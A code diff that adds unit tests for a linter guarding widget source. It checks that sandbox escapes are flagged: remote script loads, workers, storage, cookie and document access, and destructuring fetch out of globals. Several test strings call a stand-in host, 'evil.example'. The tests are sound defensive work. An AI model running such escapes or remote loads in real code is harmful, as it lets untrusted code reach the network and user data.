@@ -104,3 +104,56 @@ test('the component must be the default export', () => {
 test('a syntax error is reported rather than thrown', () => {
   assert.deepEqual(rules('export default function W( {'), ['lint.syntax']);
 });
+
+test('the remaining network, worker, storage and document escapes are refused', () => {
+  for (const statement of [
+    "importScripts('https://evil.example/x.js');",
+    "new Worker('x.js');",
+    "new SharedWorker('x.js');",
+    'new webkitRTCPeerConnection();',
+    "void caches.open('x');",
+    'void cookieStore;',
+    'void frames.parent;',
+    "self.postMessage('x');",
+    'window.location.reload();',
+    'void document.location;',
+    "document.domain = 'evil.example';",
+    "document.writeln('x');",
+    'void navigator.serviceWorker;',
+    'void document.body.outerHTML;',
+  ]) {
+    assert.deepEqual(rules(body(statement)), ['lint.banned'], statement);
+  }
+  for (const element of ['frame', 'portal']) {
+    assert.deepEqual(rules(`export default function W() { return <${element} />; }`), ['lint.element'], element);
+  }
+});
+
+test('destructuring a banned primitive out of a global object is refused', () => {
+  assert.deepEqual(rules(body('const { fetch } = window; void fetch;')), ['lint.banned']);
+  assert.deepEqual(rules(body('const { fetch: load, open: launch } = globalThis; void load; void launch;')), ['lint.banned', 'lint.banned']);
+});
+
+test('a local binding or a property may share a banned name', () => {
+  for (const statement of [
+    "const location = 'Gate B12'; void location;",
+    'const open = true; void open;',
+    "const status = { parent: 'x', top: 1, location: 'B12' }; void status.parent; void status.top; void status.location;",
+  ]) {
+    assert.deepEqual(rules(body(statement)), [], statement);
+  }
+});
+
+test('plain elements and either default-export form lint clean', () => {
+  assert.deepEqual(lintSource('export default function W() { return <div><span>On time</span><svg aria-hidden="true" /></div>; }'), []);
+  assert.deepEqual(lintSource('function Widget() { return null; }\nexport default Widget;\n'), []);
+  assert.deepEqual(lintSource('export default () => null;\n'), []);
+});
+
+test('a diagnostic names the line it found', () => {
+  const source = "export default function Widget() {\n  return null;\n}\nvoid fetch('https://evil.example');\nconst tint = `#fff`;\nvoid tint;\n";
+  assert.deepEqual(
+    lintSource(source).map(({ rule, file, line }) => ({ rule, file, line })),
+    [{ rule: 'lint.banned', file: 'widget.tsx', line: 4 }, { rule: 'lint.colour_literal', file: 'widget.tsx', line: 5 }],
+  );
+});
